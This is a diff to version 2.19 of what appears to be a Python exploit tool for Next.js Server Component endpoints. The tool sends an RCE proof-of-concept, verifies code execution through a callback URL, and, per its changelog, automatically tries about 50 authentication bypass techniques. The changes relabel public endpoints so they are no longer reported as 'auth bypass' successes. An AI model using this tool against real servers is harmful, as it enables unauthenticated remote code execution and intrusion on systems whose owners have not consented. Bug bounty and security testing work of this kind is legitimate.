@@ -7,10 +7,11 @@ Version: v2.19
 Updated: December 2025
 
 v2.19 Changes:
-- Enhanced auth bypass confirmation output with clear success indicators
-- Shows which strategy/headers worked for successful 200 responses
+- Fixed: Only claims "AUTH BYPASS" when bypass techniques actually used (not for public endpoints)
+- Distinguishes between "public endpoint" (no auth) vs "auth bypass" (bypass technique worked)
+- Enhanced endpoint accessibility reporting with clear indicators
 - Added PoC execution status section with callback verification details
-- Improved final summary with auth bypass and PoC execution confirmation
+- Improved final summary with accurate access type reporting
 
 v2.18 Changes:
 - Automatic auth bypass testing on 401/403 responses (~50 techniques)
@@ -484,14 +485,14 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
 
         print(f"\n[+] Response Status: {response.status_code}")
         
-        # AUTH BYPASS CONFIRMATION - Check if we successfully accessed the endpoint
+        # ENDPOINT ACCESSIBILITY - Check if endpoint is accessible (not a bypass, just public access)
         if response.status_code == 200:
             print(f"\n{'='*60}")
-            print("[\033[92mAUTH BYPASS SUCCESS\033[0m]")
+            print("[\033[92mENDPOINT ACCESSIBLE\033[0m]")
             print(f"{'='*60}")
-            print(f"[✓] Successfully accessed endpoint (HTTP 200)")
-            print(f"[✓] No authentication required OR bypass successful")
-            print(f"\n[*] Request Details That Worked:")
+            print(f"[✓] Endpoint returned HTTP 200")
+            print(f"[✓] No authentication required - endpoint is publicly accessible")
+            print(f"\n[*] Request Details:")
             print(f"    Method: POST")
             print(f"    URL: {test_url}")
             print(f"    Headers Used:")
@@ -500,8 +501,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
                     print(f"      {key}: {value[:60]}...")
                 else:
                     print(f"      {key}: {value}")
-            print(f"\n[!] This means the PoC can proceed without auth barriers")
-            print(f"[!] If code execution occurs, it will be unauthenticated RCE")
+            print(f"\n[!] Note: This is NOT an auth bypass - endpoint requires no authentication")
+            print(f"[!] PoC can proceed - if code execution occurs, it will be unauthenticated RCE")
             print(f"{'='*60}\n")
         elif response.status_code == 401:
             print(f"\n[\033[93mWARNING\033[0m] 401 Unauthorized - endpoint requires authentication")
@@ -585,16 +586,16 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             print(f"    [!] Callback is the ONLY reliable proof of RCE")
             print(f"{'='*60}")
 
-        # Determine auth bypass status
-        auth_bypass_success = response.status_code == 200
-        auth_bypass_strategy = None
-        if auth_bypass_success:
-            # Document which strategy worked (initial request with default headers)
-            auth_bypass_strategy = {
+        # Determine endpoint accessibility (not a bypass - just public access)
+        endpoint_accessible = response.status_code == 200
+        endpoint_access_info = None
+        if endpoint_accessible:
+            # Document endpoint access (this is NOT a bypass, just public access)
+            endpoint_access_info = {
                 'method': 'POST',
                 'url': test_url,
                 'headers_used': headers.copy(),
-                'technique': 'Default request headers (no special bypass needed OR endpoint is public)',
+                'access_type': 'public_access',  # Not a bypass, just no auth required
                 'status_code': 200
             }
         
@@ -606,8 +607,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'false_positive_warning': false_positive_warning,
             'response': response.text[:1000],
             'vulnerable': result_found and response.status_code in [200],  # Only 200 with result = vulnerable
-            'auth_bypass_success': auth_bypass_success,
-            'auth_bypass_strategy': auth_bypass_strategy,
+            'endpoint_accessible': endpoint_accessible,
+            'endpoint_access_info': endpoint_access_info,
             'callback_url': callback_url,  # Store for later reference
             'timestamp': timestamp,
             'public_ip': public_ip,
@@ -736,16 +737,16 @@ Disable with --no-auth-bypass if needed.
         print(f"{'='*60}")
         print(f"Status: {result.get('status', 'unknown')}")
         
-        # Show auth bypass confirmation in summary
-        if result.get('auth_bypass_success'):
-            print(f"\n[\033[92m✓ AUTH BYPASS CONFIRMED\033[0m]")
-            print(f"    Status: HTTP 200 (successful access)")
-            if result.get('auth_bypass_strategy'):
-                strat = result['auth_bypass_strategy']
-                print(f"    Strategy: {strat.get('technique', 'Default request')}")
-                print(f"    Method: {strat.get('method', 'POST')}")
-                print(f"    URL: {strat.get('url', 'N/A')}")
-            print(f"    [*] Endpoint is accessible without authentication")
+        # Show endpoint accessibility in summary (NOT a bypass)
+        if result.get('endpoint_accessible'):
+            print(f"\n[\033[92m✓ ENDPOINT ACCESSIBLE\033[0m]")
+            print(f"    Status: HTTP 200 (publicly accessible)")
+            if result.get('endpoint_access_info'):
+                info = result['endpoint_access_info']
+                print(f"    Access Type: Public endpoint (no authentication required)")
+                print(f"    Method: {info.get('method', 'POST')}")
+                print(f"    URL: {info.get('url', 'N/A')}")
+            print(f"    [*] Note: This is NOT an auth bypass - endpoint requires no authentication")
             print(f"    [*] PoC can proceed - running code execution test...")
 
         if 'payload' in result:
@@ -771,9 +772,10 @@ Disable with --no-auth-bypass if needed.
                 print(f"\n[✗] Request rejected ({result.get('status')}) - NOT vulnerable via this endpoint")
                 print(f"    The response data is just echoed request info, not execution")
         elif result.get('status') == 200:
-            if result.get('auth_bypass_success'):
+            if result.get('endpoint_accessible'):
                 print(f"\n[\033[92m✓\033[0m] Endpoint accessible (HTTP 200)")
-                print(f"    [*] Auth bypass successful - endpoint does not require authentication")
+                print(f"    [*] Endpoint is publicly accessible (no authentication required)")
+                print(f"    [*] Note: This is NOT an auth bypass - endpoint requires no auth")
                 print(f"    [*] PoC is running - check callback for code execution proof")
                 if not result.get('result_found'):
                     print(f"    [*] Calculation result not found in response (expected)")
@@ -807,17 +809,17 @@ Disable with --no-auth-bypass if needed.
             print(f"\n[!] Re-run with successful bypass technique + callback")
             print(f"[!] to verify full exploitation chain")
         
-        # Final summary for successful initial bypass
-        if result and result.get('auth_bypass_success') and not bypass_results:
+        # Final summary for publicly accessible endpoint (NOT a bypass)
+        if result and result.get('endpoint_accessible') and not bypass_results:
             print(f"\n{'='*60}")
             print("[\033[92mFINAL STATUS SUMMARY\033[0m]")
             print(f"{'='*60}")
-            print(f"[✓] AUTH BYPASS: SUCCESSFUL")
+            print(f"[✓] ENDPOINT ACCESS: PUBLICLY ACCESSIBLE")
             print(f"    - Endpoint returned HTTP 200 (no authentication required)")
-            if result.get('auth_bypass_strategy'):
-                strat = result['auth_bypass_strategy']
-                print(f"    - Strategy: {strat.get('technique', 'Default POST request with standard headers')}")
-                print(f"    - Method: {strat.get('method', 'POST')}")
+            print(f"    - Note: This is NOT an auth bypass - endpoint requires no authentication")
+            if result.get('endpoint_access_info'):
+                info = result['endpoint_access_info']
+                print(f"    - Method: {info.get('method', 'POST')}")
                 print(f"    - Headers used: Content-Type, Next-Action, X-Bug-Bounty-Handle, X-Security-Test, etc.")
             print(f"\n[✓] PoC EXECUTION: COMPLETED")
             print(f"    - Payload sent successfully")
